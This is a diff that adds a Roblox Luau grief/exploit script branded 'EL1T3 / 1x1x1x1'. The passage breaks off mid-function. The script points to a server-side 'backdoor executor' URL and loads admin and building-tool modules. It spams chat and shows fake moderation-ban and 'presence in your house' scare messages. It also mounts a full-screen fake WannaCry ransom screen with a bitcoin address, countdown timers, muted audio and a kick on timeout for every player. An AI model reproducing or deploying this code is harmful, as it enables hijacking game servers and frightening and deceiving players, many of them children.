@@ -1,0 +1,4025 @@
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local TeleportService = game:GetService("TeleportService")
+local Lighting = game:GetService("Lighting")
+local TextChatService = game:GetService("TextChatService")
+local Teams = game:GetService("Teams")
+local SoundService = game:GetService("SoundService")
+
+local IS_CLIENT, IS_SERVER = RunService:IsClient(), RunService:IsServer()
+
+-- ============================================================================
+-- On the local side, there is no need to rewrite `yourusername`; GUI starts immediately.
+-- On the server side, put any number of Roblox usernames/display names in TARGET_USERNAMES.
+-- If the table is empty {}, the GUI will not launch on the server for anyone.
+-- ============================================================================
+local TARGET_USERNAMES = {
+	"YourUsernameTypeHere",
+	-- "Kamos1",
+	-- "Kamos2",
+}
+
+local function normalizeUsername(name)
+	if type(name) ~= "string" then return "" end
+	return name:gsub("^%s+", ""):gsub("%s+$", ""):lower()
+end
+
+local ALLOWED_USERNAME_SET = {}
+for _, rawName in ipairs(TARGET_USERNAMES) do
+	local norm = normalizeUsername(rawName)
+	if norm ~= "" then
+		ALLOWED_USERNAME_SET[norm] = true
+	end
+end
+
+local function hasConfiguredUsernames()
+	return next(ALLOWED_USERNAME_SET) ~= nil
+end
+
+local function isAllowedPlayer(plr)
+	if not plr or not plr:IsA("Player") then return false end
+	if IS_CLIENT then return true end
+	if not hasConfiguredUsernames() then return false end
+	local n1 = normalizeUsername(plr.Name)
+	local n2 = normalizeUsername(plr.DisplayName)
+	return (n1 ~= "" and ALLOWED_USERNAME_SET[n1] == true)
+		or (n2 ~= "" and ALLOWED_USERNAME_SET[n2] == true)
+end
+-- ============================================================================
+
+local VirtualUser = select(2, pcall(function() return game:GetService("VirtualUser") end))
+local VirtualInputManager = select(2, pcall(function() return game:GetService("VirtualInputManager") end))
+local player = IS_CLIENT and select(2, pcall(function() return Players.LocalPlayer end)) or nil
+local mouse = (IS_CLIENT and player) and select(2, pcall(function() return player:GetMouse() end)) or nil
+
+local DECAL_ID = "rbxassetid://129522351925015"
+local PARTICLE_ID = "rbxassetid://129522351925015"
+local OLD_1X_ASSET_ID = "932583757"
+local OLD_1X_DECAL_ID = "rbxassetid://" .. OLD_1X_ASSET_ID
+local OLD_1X_LEGACY_ID = "http://www.roblox.com/asset/?id=" .. OLD_1X_ASSET_ID
+local TEAM_EL1T3_DECAL_ID = "rbxassetid://134112568925657"
+local ALLAHU_AKBAR_AUDIO_ID = "rbxassetid://95454771959019"
+local HALLELUJAH_AUDIO_ID = "rbxassetid://1842160849"
+local ALLAHU_AKBAR_DECAL_ID = "rbxassetid://71797260343477"
+local HALLELUJAH_DECAL_ID = "rbxassetid://112487424421900"
+local YOUR_SCRIPTS_AUDIO_ID = "rbxassetid://137581198061053"
+local SERVER_BURN_AUDIO_ID = "rbxassetid://129672214850442"
+local REAL_AUDIO_ID = "rbxassetid://97852528632885"
+local MANGO_PHONK_ID = "rbxassetid://113568851878579"
+local PHONK_1_ID = "rbxassetid://140667339171815"
+local PHONK_2_ID = "rbxassetid://124170748342120"
+local PHONK_3_ID = "rbxassetid://104603824839639"
+local CRY_FOR_ME_ID = "rbxassetid://75587466442607"
+local JUMPSTYLE_AUDIO_ID = "rbxassetid://1839246711"
+local JUMPSCARE_DECAL_ID = "rbxassetid://79936547295184"
+local JUMPSCARE_AUDIO_ID = "rbxassetid://74464434454195"
+local HABBY_HUB_MODULE_ID = 104239303577263
+local HD_ADMIN_MODULE_ID = 81617033539318
+local EPIC_BACKDOOR_URL = "https://scriptblox.com/raw/Universal-Script-Epic-Backdoor-SS-Executor-227858"
+local F3X_MODULE_ID = 4869378421
+local BAN_HAMMER_MODULE_ID = 5448035802
+local DISCORD_LINK = "https://discord.gg/n6s2VcYA8B"
+local YOUTUBE_LINK = "https://www.youtube.com/@1x1x1x1-z5h"
+local ROBLOX_GROUP_STATUS = "SOON"
+local DEFAULT_SPAM_MSG = "JOIN EL1T3 NOW HACKED BY 1X1X1X1"
+local STATIC_HINT_MSG = "This Server is fucked by EL1T3 TEAM"
+
+local ERROR_1001_MSG = "1x1x1x1 // EL1T3 TRANSMISSION: Another presence has been detected in your house. If you are alone, contact emergency services immediately. (Error Code: 1001)"
+local ERROR_267_MSG = "Moderation Notice: Your account is scheduled for a ban in the upcoming days due to exploit usage and inappropriate conduct, followed by permanent account termination. (Error Code: 267)"
+
+-- ============================================================================
+-- WANNA CRY POPUPS SYSTEM (lehce pomalejsi, po celem screenu, auto-mnozeni)
+-- ============================================================================
+local WANNACRY_CONFIG = {
+	BG_ID = "rbxassetid://102852128600862",
+	LOCK_ID = "rbxassetid://16477673803",
+	BTC_ID = "rbxassetid://137835834063559",
+	SOUND_ID = "rbxassetid://131708837601656",
+	BTC_ADDRESS = "115p7UMMnoj1pMvkpHijcRdfJNXj6LrLn",
+	DURATION_SEC = 120,
+	LOST_DURATION_SEC = 120,
+	SHUTDOWN_MSG = "all your files are gone",
+	KICK_ON_TIMEOUT = true,
+	MAX_WINDOWS = 35,
+	DRAGGABLE_WINDOWS = true,
+	AUTO_MOVE_WINDOWS = true,
+	MOVE_SPEED_MULT = 0.85,
+	SPAM_BOOST_PER_WIN = 0.06,
+	SPAM_BOOST_MAX = 1.35,
+	BOUNCE_STEP_WAIT = 0.055,
+	AUTO_SPAWN_IDLE = true,
+	IDLE_SPAWN_INTERVAL = 4.5,
+	IDLE_SPAWN_COUNT = 1,
+	VIRTUAL_WIDTH = 1366,
+	VIRTUAL_HEIGHT = 768,
+	WIN_WIDTH = 680,
+	WIN_HEIGHT = 465,
+	FULL_TEXT = [[What Happened to My Computer?
+Your important files are encrypted.
+Many of your documents, photos, videos, databases and other files are no longer accessible because they have been encrypted. Maybe you are busy looking for a way to recover your files, but do not waste your time. Nobody can recover your files without our decryption service.
+
+Can I Recover My Files?
+Sure. We guarantee that you can recover all your files safely and easily. But you have not so enough time.
+You can decrypt some of your files for free. Try now by clicking <Decrypt>.
+But if you want to decrypt all your files, you need to pay.
+You only have 3 days to submit the payment. After that the price will be doubled.
+Also, if you don't pay in 7 days, you won't be able to recover your files forever.
+We will have free events for users who are so poor that they couldn't pay in 6 months.
+
+How Do I Pay?
+Payment is accepted in Bitcoin only. For more information, click <About bitcoin>.
+Please check the current price of Bitcoin and buy some bitcoins. For more information, click <How to buy bitcoins>.
+And send the correct amount to the address specified in this window.
+After your payment, click <Check Payment>. Best time to check: 9:00am - 11:00am GMT from Monday to Friday.
+Once the payment is checked, you can start decrypting your files immediately.
+
+Contact
+If you need our assistance, send a message by clicking <Contact>.
+We strongly recommend you to not remove this software, and disable your anti-virus for a while, until you pay and the payment gets processed. If your anti-virus gets updated and removes this software automatically, it will not be able to recover your files even if you pay!]],
+}
+
+local wcActive = false
+local wcSessionId = 0
+local wcEndClock = 0
+local wcLostEndClock = 0
+local wcSavedVolumes = {}
+local wcMuteConn = nil
+local wcLoops = {}
+
+local function wcNowClock()
+	local ok, t = pcall(function() return workspace:GetServerTimeNow() end)
+	if ok and type(t) == "number" and t > 0 then return t end
+	return os.clock()
+end
+
+local function wcFormatCountdown(sec)
+	local s = math.max(0, math.floor(sec))
+	return string.format("%02d:%02d:%02d", math.floor(s / 3600), math.floor((s % 3600) / 60), s % 60)
+end
+
+local function wcSetSoundsMuted(muted)
+	for _, root in ipairs({ workspace, SoundService }) do
+		for _, obj in ipairs(root:GetDescendants()) do
+			if obj:IsA("Sound") and obj.Name ~= "EL1T3_WannaCrySound" then
+				if muted then
+					if wcSavedVolumes[obj] == nil then wcSavedVolumes[obj] = obj.Volume end
+					pcall(function() obj.Volume = 0; obj.Playing = false end)
+				elseif wcSavedVolumes[obj] ~= nil then
+					pcall(function() obj.Volume = wcSavedVolumes[obj] end)
+				end
+			end
+		end
+	end
+	if not muted then table.clear(wcSavedVolumes) end
+end
+
+local function wcPlaySound(parent)
+	pcall(function()
+		local snd = Instance.new("Sound")
+		snd.Name = "EL1T3_WannaCrySound"
+		snd.SoundId = WANNACRY_CONFIG.SOUND_ID
+		snd.Volume = 10
+		snd.Parent = parent or workspace
+		snd:Play()
+		snd.Ended:Connect(function() pcall(function() snd:Destroy() end) end)
+		task.delay(15, function() if snd and snd.Parent then pcall(function() snd:Destroy() end) end end)
+	end)
+end
+
+local function wcClearGuiContainer(container)
+	if not container then return end
+	for _, name in ipairs({ "EL1T3_WANNACRY_BG", "EL1T3_WANNACRY_POPUPS" }) do
+		local g = container:FindFirstChild(name)
+		if g then pcall(function() g:Destroy() end) end
+	end
+end
+
+local function wcBuildStaticBg(pg)
+	local bgGui = Instance.new("ScreenGui")
+	bgGui.Name = "EL1T3_WANNACRY_BG"
+	bgGui.DisplayOrder = 940
+	bgGui.ResetOnSpawn = false
+	bgGui.IgnoreGuiInset = true
+	bgGui.Parent = pg
+
+	local bgImg = Instance.new("ImageLabel")
+	bgImg.Name = "StaticBg"
+	bgImg.Size = UDim2.new(1, 0, 1, 0)
+	bgImg.Position = UDim2.new(0, 0, 0, 0)
+	bgImg.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+	bgImg.BorderSizePixel = 0
+	bgImg.Image = WANNACRY_CONFIG.BG_ID
+	bgImg.ScaleType = Enum.ScaleType.Stretch
+	bgImg.ZIndex = 1
+	bgImg.Parent = bgGui
+end
+
+local function wcAddMeterBar(parent, zBase)
+	local barClip = Instance.new("Frame")
+	barClip.Size = UDim2.new(0, 11, 1, -12)
+	barClip.Position = UDim2.new(1, -17, 0, 6)
+	barClip.BackgroundColor3 = Color3.fromRGB(45, 5, 5)
+	barClip.BorderSizePixel = 1
+	barClip.BorderColor3 = Color3.fromRGB(255, 255, 255)
+	barClip.ClipsDescendants = true
+	barClip.ZIndex = zBase + 1
+	barClip.Parent = parent
+
+	local fill = Instance.new("Frame")
+	fill.Size = UDim2.new(1, 0, 1, 0)
+	fill.Position = UDim2.new(0, 0, 0, 0)
+	fill.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	fill.BorderSizePixel = 0
+	fill.ZIndex = zBase + 2
+	fill.Parent = barClip
+
+	pcall(function()
+		local grad = Instance.new("UIGradient")
+		grad.Rotation = 90
+		grad.Color = ColorSequence.new({
+			ColorSequenceKeypoint.new(0, Color3.fromRGB(20, 220, 20)),
+			ColorSequenceKeypoint.new(0.65, Color3.fromRGB(235, 210, 20)),
+			ColorSequenceKeypoint.new(1, Color3.fromRGB(220, 25, 25)),
+		})
+		grad.Parent = fill
+	end)
+	return fill
+end
+
+local function wcCreateTimerBox(parent, yPos, headerText, initialText, zBase)
+	local box = Instance.new("Frame")
+	box.Size = UDim2.new(0, 156, 0, 92)
+	box.Position = UDim2.new(0, 10, 0, yPos)
+	box.BackgroundColor3 = Color3.fromRGB(112, 12, 12)
+	box.BorderSizePixel = 1
+	box.BorderColor3 = Color3.fromRGB(230, 200, 200)
+	box.ZIndex = zBase
+	box.Parent = parent
+
+	local fill = wcAddMeterBar(box, zBase)
+
+	local hdr = Instance.new("TextLabel")
+	hdr.Size = UDim2.new(1, -28, 0, 34)
+	hdr.Position = UDim2.new(0, 5, 0, 3)
+	hdr.BackgroundTransparency = 1
+	hdr.Text = headerText
+	hdr.TextColor3 = Color3.fromRGB(255, 225, 70)
+	hdr.Font = Enum.Font.GothamBold
+	hdr.TextSize = 11
+	hdr.TextWrapped = true
+	hdr.ZIndex = zBase + 1
+	hdr.Parent = box
+
+	local lbl = Instance.new("TextLabel")
+	lbl.Size = UDim2.new(1, -28, 0, 44)
+	lbl.Position = UDim2.new(0, 5, 0, 40)
+	lbl.BackgroundTransparency = 1
+	lbl.Text = initialText
+	lbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+	lbl.Font = Enum.Font.Code
+	lbl.TextSize = 18
+	lbl.ZIndex = zBase + 1
+	lbl.Parent = box
+
+	return lbl, fill
+end
+
+local function wcCountWindows(holder)
+	local count = 0
+	for _, child in ipairs(holder:GetChildren()) do
+		if child:IsA("Frame") and child.Name:find("WannaCryWin_", 1, true) then count += 1 end
+	end
+	return count
+end
+
+local function wcFullScreenPos(index, w, h)
+	local cols, rows = 4, 3
+	local slot = (index - 1) % (cols * rows)
+	local col = slot % cols
+	local row = math.floor(slot / cols)
+	local spanX = math.max(80, WANNACRY_CONFIG.VIRTUAL_WIDTH - w - 16)
+	local spanY = math.max(60, WANNACRY_CONFIG.VIRTUAL_HEIGHT - h - 16)
+	return 8 + (col / math.max(1, cols - 1)) * spanX, 8 + (row / math.max(1, rows - 1)) * spanY
+end
+
+local function wcCreatePopupWindow(holder, index, currentId, onUserAction, onCloseSpawnMore)
+	if wcCountWindows(holder) >= WANNACRY_CONFIG.MAX_WINDOWS then return nil end
+	local w, h = WANNACRY_CONFIG.WIN_WIDTH, WANNACRY_CONFIG.WIN_HEIGHT
+	local zBase = 20 + math.min(wcCountWindows(holder), 40) * 5
+
+	local win = Instance.new("Frame")
+	win.Name = "WannaCryWin_" .. tostring(index)
+	win.Size = UDim2.new(0, w, 0, h)
+
+	local startX, startY = wcFullScreenPos(index, w, h)
+	if index == 1 then
+		startX = math.floor((WANNACRY_CONFIG.VIRTUAL_WIDTH - w) * 0.5)
+		startY = math.floor((WANNACRY_CONFIG.VIRTUAL_HEIGHT - h) * 0.5)
+	end
+
+	local angle = (index * 1.15) + (math.random() * 0.7 - 0.35)
+	local baseSpeed = 88 + math.random(10, 28)
+	local baseVx = math.cos(angle) * baseSpeed
+	local baseVy = math.sin(angle) * baseSpeed * 0.78
+
+	win:SetAttribute("PosX", startX)
+	win:SetAttribute("PosY", startY)
+	win:SetAttribute("VelX", baseVx)
+	win:SetAttribute("VelY", baseVy)
+	win.Position = UDim2.new(startX / WANNACRY_CONFIG.VIRTUAL_WIDTH, 0, startY / WANNACRY_CONFIG.VIRTUAL_HEIGHT, 0)
+	win.BackgroundColor3 = Color3.fromRGB(128, 14, 14)
+	win.BorderSizePixel = 2
+	win.BorderColor3 = Color3.fromRGB(235, 235, 235)
+	win.Active = WANNACRY_CONFIG.DRAGGABLE_WINDOWS
+	win.Draggable = WANNACRY_CONFIG.DRAGGABLE_WINDOWS
+	win.ZIndex = zBase
+	win.Parent = holder
+
+	win.InputBegan:Connect(function(input)
+		if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+			if onUserAction then onUserAction() end
+		end
+	end)
+
+	local topBar = Instance.new("Frame")
+	topBar.Size = UDim2.new(1, 0, 0, 36)
+	topBar.BackgroundColor3 = Color3.fromRGB(102, 8, 8)
+	topBar.BorderSizePixel = 0
+	topBar.ZIndex = zBase + 1
+	topBar.Parent = win
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -225, 1, 0)
+	title.Position = UDim2.new(0, 178, 0, 0)
+	title.BackgroundTransparency = 1
+	title.Text = "Ooops, your files have been encrypted!"
+	title.TextColor3 = Color3.fromRGB(255, 255, 255)
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 18
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.ZIndex = zBase + 2
+	title.Parent = topBar
+
+	local closeBtn = Instance.new("TextButton")
+	closeBtn.Size = UDim2.new(0, 30, 0, 26)
+	closeBtn.Position = UDim2.new(1, -36, 0, 5)
+	closeBtn.BackgroundColor3 = Color3.fromRGB(205, 35, 35)
+	closeBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+	closeBtn.Text = "X"
+	closeBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+	closeBtn.Font = Enum.Font.GothamBold
+	closeBtn.TextSize = 16
+	closeBtn.ZIndex = zBase + 3
+	closeBtn.Parent = topBar
+
+	local lockFrame = Instance.new("Frame")
+	lockFrame.Size = UDim2.new(0, 156, 0, 116)
+	lockFrame.Position = UDim2.new(0, 10, 0, 44)
+	lockFrame.BackgroundTransparency = 1
+	lockFrame.BorderSizePixel = 2
+	lockFrame.BorderColor3 = Color3.fromRGB(255, 255, 255)
+	lockFrame.ZIndex = zBase + 2
+	lockFrame.Parent = win
+
+	local lockImg = Instance.new("ImageLabel")
+	lockImg.Size = UDim2.new(1, -6, 1, -6)
+	lockImg.Position = UDim2.new(0, 3, 0, 3)
+	lockImg.BackgroundTransparency = 1
+	lockImg.Image = WANNACRY_CONFIG.LOCK_ID
+	lockImg.ScaleType = Enum.ScaleType.Fit
+	lockImg.ZIndex = zBase + 3
+	lockImg.Parent = lockFrame
+
+	local payTimerLbl, payFill = wcCreateTimerBox(win, 166, "Payment will be raised on\nTime Left (2 min)", wcFormatCountdown(wcEndClock - wcNowClock()), zBase + 2)
+	local lostTimerLbl, lostFill = wcCreateTimerBox(win, 264, "Your files will be lost on\nTime Left (2 min)", wcFormatCountdown(wcLostEndClock - wcNowClock()), zBase + 2)
+
+	local statusLbl = Instance.new("TextLabel")
+	statusLbl.Size = UDim2.new(1, -188, 0, 18)
+	statusLbl.Position = UDim2.new(0, 178, 1, -22)
+	statusLbl.BackgroundTransparency = 1
+	statusLbl.Text = ""
+	statusLbl.TextColor3 = Color3.fromRGB(255, 235, 140)
+	statusLbl.Font = Enum.Font.Code
+	statusLbl.TextSize = 12
+	statusLbl.TextXAlignment = Enum.TextXAlignment.Left
+	statusLbl.ZIndex = zBase + 3
+	statusLbl.Parent = win
+
+	local function makeLink(text, yPos, size, bold)
+		local b = Instance.new("TextButton")
+		b.Size = UDim2.new(0, 156, 0, 20)
+		b.Position = UDim2.new(0, 10, 0, yPos)
+		b.BackgroundTransparency = 1
+		b.Text = text
+		b.TextColor3 = Color3.fromRGB(115, 195, 255)
+		b.Font = bold and Enum.Font.GothamBold or Enum.Font.Gotham
+		b.TextSize = size
+		b.TextXAlignment = Enum.TextXAlignment.Left
+		b.ZIndex = zBase + 3
+		b.Parent = win
+		b.MouseButton1Click:Connect(function()
+			if onUserAction then onUserAction() end
+			statusLbl.Text = text .. " — info in text panel."
+		end)
+	end
+
+	makeLink("About bitcoin", 366, 12, false)
+	makeLink("How to buy bitcoins?", 388, 12, false)
+	makeLink("Contact Us", 412, 14, true)
+
+	local scrollFrame = Instance.new("ScrollingFrame")
+	scrollFrame.Size = UDim2.new(1, -188, 1, -176)
+	scrollFrame.Position = UDim2.new(0, 178, 0, 44)
+	scrollFrame.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	scrollFrame.BorderSizePixel = 2
+	scrollFrame.BorderColor3 = Color3.fromRGB(210, 210, 210)
+	scrollFrame.ScrollBarThickness = 12
+	scrollFrame.ScrollingDirection = Enum.ScrollingDirection.Y
+	scrollFrame.CanvasSize = UDim2.new(0, 0, 0, 1180)
+	scrollFrame.ZIndex = zBase + 2
+	scrollFrame.Parent = win
+
+	local bodyLbl = Instance.new("TextLabel")
+	bodyLbl.Size = UDim2.new(1, -24, 0, 1150)
+	bodyLbl.Position = UDim2.new(0, 10, 0, 8)
+	bodyLbl.BackgroundTransparency = 1
+	bodyLbl.Text = WANNACRY_CONFIG.FULL_TEXT
+	bodyLbl.TextColor3 = Color3.fromRGB(0, 0, 0)
+	bodyLbl.Font = Enum.Font.SourceSans
+	bodyLbl.TextSize = 17
+	bodyLbl.TextWrapped = true
+	bodyLbl.TextXAlignment = Enum.TextXAlignment.Left
+	bodyLbl.TextYAlignment = Enum.TextYAlignment.Top
+	bodyLbl.ZIndex = zBase + 3
+	bodyLbl.Parent = scrollFrame
+
+	local payStrip = Instance.new("Frame")
+	payStrip.Size = UDim2.new(1, -188, 0, 76)
+	payStrip.Position = UDim2.new(0, 178, 1, -124)
+	payStrip.BackgroundColor3 = Color3.fromRGB(112, 12, 12)
+	payStrip.BorderSizePixel = 1
+	payStrip.BorderColor3 = Color3.fromRGB(230, 200, 200)
+	payStrip.ZIndex = zBase + 2
+	payStrip.Parent = win
+
+	local btcCard = Instance.new("Frame")
+	btcCard.Size = UDim2.new(0, 94, 1, -10)
+	btcCard.Position = UDim2.new(0, 5, 0, 5)
+	btcCard.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	btcCard.BorderSizePixel = 1
+	btcCard.BorderColor3 = Color3.fromRGB(200, 200, 200)
+	btcCard.ZIndex = zBase + 3
+	btcCard.Parent = payStrip
+
+	local btcImg = Instance.new("ImageLabel")
+	btcImg.Size = UDim2.new(1, -6, 1, -6)
+	btcImg.Position = UDim2.new(0, 3, 0, 3)
+	btcImg.BackgroundTransparency = 1
+	btcImg.Image = WANNACRY_CONFIG.BTC_ID
+	btcImg.ScaleType = Enum.ScaleType.Fit
+	btcImg.ZIndex = zBase + 4
+	btcImg.Parent = btcCard
+
+	local paymentHdr = Instance.new("TextLabel")
+	paymentHdr.Size = UDim2.new(1, -108, 0, 20)
+	paymentHdr.Position = UDim2.new(0, 105, 0, 5)
+	paymentHdr.BackgroundTransparency = 1
+	paymentHdr.Text = "Send $300 worth of bitcoin to this address:"
+	paymentHdr.TextColor3 = Color3.fromRGB(255, 225, 70)
+	paymentHdr.Font = Enum.Font.GothamBold
+	paymentHdr.TextSize = 12
+	paymentHdr.TextXAlignment = Enum.TextXAlignment.Left
+	paymentHdr.ZIndex = zBase + 3
+	paymentHdr.Parent = payStrip
+
+	local btcBox = Instance.new("TextBox")
+	btcBox.Size = UDim2.new(1, -174, 0, 32)
+	btcBox.Position = UDim2.new(0, 105, 0, 30)
+	btcBox.BackgroundColor3 = Color3.fromRGB(255, 255, 255)
+	btcBox.BorderSizePixel = 1
+	btcBox.BorderColor3 = Color3.fromRGB(180, 180, 180)
+	btcBox.Text = WANNACRY_CONFIG.BTC_ADDRESS
+	btcBox.TextColor3 = Color3.fromRGB(0, 0, 0)
+	btcBox.Font = Enum.Font.Code
+	btcBox.TextSize = 13
+	btcBox.ClearTextOnFocus = false
+	btcBox.ZIndex = zBase + 4
+	btcBox.Parent = payStrip
+
+	local copyBtn = Instance.new("TextButton")
+	copyBtn.Size = UDim2.new(0, 60, 0, 32)
+	copyBtn.Position = UDim2.new(1, -66, 0, 30)
+	copyBtn.BackgroundColor3 = Color3.fromRGB(225, 225, 225)
+	copyBtn.BorderSizePixel = 1
+	copyBtn.BorderColor3 = Color3.fromRGB(255, 255, 255)
+	copyBtn.Text = "Copy"
+	copyBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+	copyBtn.Font = Enum.Font.GothamBold
+	copyBtn.TextSize = 13
+	copyBtn.ZIndex = zBase + 4
+	copyBtn.Parent = payStrip
+
+	local checkBtn = Instance.new("TextButton")
+	checkBtn.Size = UDim2.new(0.5, -98, 0, 28)
+	checkBtn.Position = UDim2.new(0, 178, 1, -44)
+	checkBtn.BackgroundColor3 = Color3.fromRGB(225, 225, 225)
+	checkBtn.Text = "Check Payment"
+	checkBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+	checkBtn.Font = Enum.Font.GothamBold
+	checkBtn.TextSize = 13
+	checkBtn.ZIndex = zBase + 3
+	checkBtn.Parent = win
+
+	local decryptBtn = Instance.new("TextButton")
+	decryptBtn.Size = UDim2.new(0.5, -98, 0, 28)
+	decryptBtn.Position = UDim2.new(0.5, 10, 1, -44)
+	decryptBtn.BackgroundColor3 = Color3.fromRGB(225, 225, 225)
+	decryptBtn.Text = "Decrypt"
+	decryptBtn.TextColor3 = Color3.fromRGB(0, 0, 0)
+	decryptBtn.Font = Enum.Font.GothamBold
+	decryptBtn.TextSize = 13
+	decryptBtn.ZIndex = zBase + 3
+	decryptBtn.Parent = win
+
+	copyBtn.MouseButton1Click:Connect(function()
+		if onUserAction then onUserAction() end
+		pcall(function() btcBox:CaptureFocus() end)
+		statusLbl.Text = "Address ready: " .. WANNACRY_CONFIG.BTC_ADDRESS
+	end)
+	checkBtn.MouseButton1Click:Connect(function()
+		if onUserAction then onUserAction() end
+		statusLbl.Text = "Payment not detected yet."
+	end)
+	decryptBtn.MouseButton1Click:Connect(function()
+		if onUserAction then onUserAction() end
+		statusLbl.Text = "Decryption key required."
+	end)
+	closeBtn.MouseButton1Click:Connect(function()
+		if not wcActive or wcSessionId ~= currentId then return end
+		if onUserAction then onUserAction() end
+		wcPlaySound(holder)
+		pcall(function() win:Destroy() end)
+		if onCloseSpawnMore then onCloseSpawnMore(2) end
+	end)
+
+	if WANNACRY_CONFIG.AUTO_MOVE_WINDOWS then
+		local lastStep, driftTimer = os.clock(), 0
+		local moveThread = task.spawn(function()
+			while wcActive and wcSessionId == currentId and win.Parent and holder.Parent do
+				local now = os.clock()
+				local dt = math.min(0.15, now - lastStep)
+				lastStep = now
+				driftTimer += dt
+
+				local maxX = math.max(4, WANNACRY_CONFIG.VIRTUAL_WIDTH - w - 4)
+				local maxY = math.max(4, WANNACRY_CONFIG.VIRTUAL_HEIGHT - h - 4)
+
+				local winCount = wcCountWindows(holder)
+				local spamBoost = 1 + math.min(WANNACRY_CONFIG.SPAM_BOOST_MAX, math.max(0, winCount - 1) * WANNACRY_CONFIG.SPAM_BOOST_PER_WIN)
+				local speed = WANNACRY_CONFIG.MOVE_SPEED_MULT * spamBoost
+
+				local px = win:GetAttribute("PosX") or startX
+				local py = win:GetAttribute("PosY") or startY
+				local vx = win:GetAttribute("VelX") or baseVx
+				local vy = win:GetAttribute("VelY") or baseVy
+
+				if driftTimer >= 3.4 then
+					driftTimer = 0
+					local turn = (math.random() * 0.55 - 0.275)
+					local cosT, sinT = math.cos(turn), math.sin(turn)
+					vx, vy = vx * cosT - vy * sinT, vx * sinT + vy * cosT
+				end
+
+				px += vx * speed * dt
+				py += vy * speed * dt
+
+				if px <= 4 then px = 4; vx = math.abs(vx)
+				elseif px >= maxX then px = maxX; vx = -math.abs(vx) end
+				if py <= 4 then py = 4; vy = math.abs(vy)
+				elseif py >= maxY then py = maxY; vy = -math.abs(vy) end
+
+				win:SetAttribute("PosX", px)
+				win:SetAttribute("PosY", py)
+				win:SetAttribute("VelX", vx)
+				win:SetAttribute("VelY", vy)
+				win.Position = UDim2.new(px / WANNACRY_CONFIG.VIRTUAL_WIDTH, 0, py / WANNACRY_CONFIG.VIRTUAL_HEIGHT, 0)
+				task.wait(WANNACRY_CONFIG.BOUNCE_STEP_WAIT)
+			end
+		end)
+		table.insert(wcLoops, moveThread)
+	end
+
+	return { pay = payTimerLbl, payFill = payFill, lost = lostTimerLbl, lostFill = lostFill }
+end
+
+local function wcMountForPlayer(plr, currentId)
+	local pg = plr:FindFirstChildOfClass("PlayerGui") or plr:WaitForChild("PlayerGui", 8)
+	if not pg or not wcActive or wcSessionId ~= currentId then return end
+
+	wcClearGuiContainer(pg)
+	wcBuildStaticBg(pg)
+
+	local popGui = Instance.new("ScreenGui")
+	popGui.Name = "EL1T3_WANNACRY_POPUPS"
+	popGui.DisplayOrder = 950
+	popGui.ResetOnSpawn = false
+	popGui.IgnoreGuiInset = true
+	popGui.Parent = pg
+
+	local holder = Instance.new("Frame")
+	holder.Name = "Holder"
+	holder.Size = UDim2.new(1, 0, 1, 0)
+	holder.BackgroundTransparency = 1
+	holder.Parent = popGui
+
+	local timers, nextIndex, lastActionClock = {}, 0, os.clock()
+	local function markAction() lastActionClock = os.clock() end
+
+	local function spawnBatch(n)
+		for _ = 1, n do
+			nextIndex += 1
+			local ok, entry = pcall(wcCreatePopupWindow, holder, nextIndex, currentId, markAction, spawnBatch)
+			if ok and entry then table.insert(timers, entry) end
+		end
+	end
+
+	wcPlaySound(holder)
+	spawnBatch(1)
+
+	if WANNACRY_CONFIG.AUTO_SPAWN_IDLE then
+		local idleThread = task.spawn(function()
+			while wcActive and wcSessionId == currentId and popGui.Parent do
+				task.wait(1)
+				if (os.clock() - lastActionClock) >= WANNACRY_CONFIG.IDLE_SPAWN_INTERVAL then
+					lastActionClock = os.clock()
+					if wcCountWindows(holder) < WANNACRY_CONFIG.MAX_WINDOWS then
+						wcPlaySound(holder)
+						spawnBatch(WANNACRY_CONFIG.IDLE_SPAWN_COUNT)
+					end
+				end
+			end
+		end)
+		table.insert(wcLoops, idleThread)
+	end
+
+	local loopThread = task.spawn(function()
+		while wcActive and wcSessionId == currentId and popGui.Parent do
+			local tNow = wcNowClock()
+			local payRem = math.max(0, wcEndClock - tNow)
+			local lostRem = math.max(0, wcLostEndClock - tNow)
+			local payText = wcFormatCountdown(payRem)
+			local lostText = wcFormatCountdown(lostRem)
+			local payRatio = math.clamp(payRem / math.max(1, WANNACRY_CONFIG.DURATION_SEC), 0, 1)
+			local lostRatio = math.clamp(lostRem / math.max(1, WANNACRY_CONFIG.LOST_DURATION_SEC), 0, 1)
+
+			for i = #timers, 1, -1 do
+				local entry = timers[i]
+				if entry.pay and entry.pay.Parent then
+					entry.pay.Text = payText
+					if entry.payFill and entry.payFill.Parent then
+						entry.payFill.Size = UDim2.new(1, 0, payRatio, 0)
+						entry.payFill.Position = UDim2.new(0, 0, 1 - payRatio, 0)
+					end
+					if entry.lost and entry.lost.Parent then entry.lost.Text = lostText end
+					if entry.lostFill and entry.lostFill.Parent then
+						entry.lostFill.Size = UDim2.new(1, 0, lostRatio, 0)
+						entry.lostFill.Position = UDim2.new(0, 0, 1 - lostRatio, 0)
+					end
+				else
+					table.remove(timers, i)
+				end
+			end
+			task.wait(0.2)
+		end
+	end)
+	table.insert(wcLoops, loopThread)
+end
+
+local function cleanWannaCryPopups(contextPlayer)
+	wcActive = false
+	wcSessionId += 1
+	if wcMuteConn then wcMuteConn:Disconnect(); wcMuteConn = nil end
+	for _, th in ipairs(wcLoops) do pcall(task.cancel, th) end
+	table.clear(wcLoops)
+	wcSetSoundsMuted(false)
+
+	if IS_SERVER then
+		for _, plr in ipairs(Players:GetPlayers()) do
+			wcClearGuiContainer(plr:FindFirstChildOfClass("PlayerGui"))
+		end
+	elseif player then
+		wcClearGuiContainer(player:FindFirstChildOfClass("PlayerGui"))
+	end
+	if contextPlayer then
